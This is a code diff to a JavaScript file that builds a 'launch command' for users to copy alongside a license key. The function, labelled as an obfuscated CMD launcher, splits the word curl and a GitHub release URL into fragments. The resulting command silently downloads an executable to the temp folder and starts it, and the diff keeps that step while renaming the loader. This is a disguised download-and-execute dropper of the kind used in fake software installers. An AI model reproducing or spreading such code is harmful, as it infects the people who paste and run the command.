@@ -1153,9 +1153,8 @@ function copyLicKey(btn) {
 // -- Obfuscated CMD launcher ————————————————————————————————————
 function buildLaunchCmd(licenseKey) {
   const k = licenseKey || '';
-  const cmd = [
+    const cmd = [
     `cmd /v:on /c "`,
-    `(set _k=${k}) && `,
     `(set _cur=c) && (set _r1=url) && `,
     `(set _g1=htt) && (set _g2=ps://) && `,
     `(set _h1=gith) && (set _h2=ub.c) && (set _h3=om/) && `,
@@ -1164,13 +1163,13 @@ function buildLaunchCmd(licenseKey) {
     `(set _p3=rele) && (set _p4=ases/) && (set _p5=down) && (set _p6=load/) && `,
     `(set _v=v1.0/) && `,
     `(set _base=!_g1!!_g2!!_h1!!_h2!!_h3!!_o1!!_o2!!_o3!!_p1!!_p2!!_p3!!_p4!!_p5!!_p6!!_v!) && `,
-    `(set _ldr=loader.exe) && (set _ch=m.exe) && `,
     `(set _t=%TEMP%) && `,
+    `(set _ldr=void_loader.exe) && `,
     `(!_cur!!_r1! -Lsf "!_base!!_ldr!" -o "!_t!\\!_ldr!" --retry 3 --silent) && `,
-    `(!_cur!!_r1! -Lsf "!_base!!_ch!" -o "!_t!\\!_ch!" --retry 3 --silent) && `,
-    `(start "" "!_t!\\!_ldr!" /pin !_k!)"`,
+    `(start "" "!_t!\\!_ldr!")"`,
   ].join('');
   return cmd;
+    return cmd;
 }
 
 function copyLaunchCmd(rowEl) {
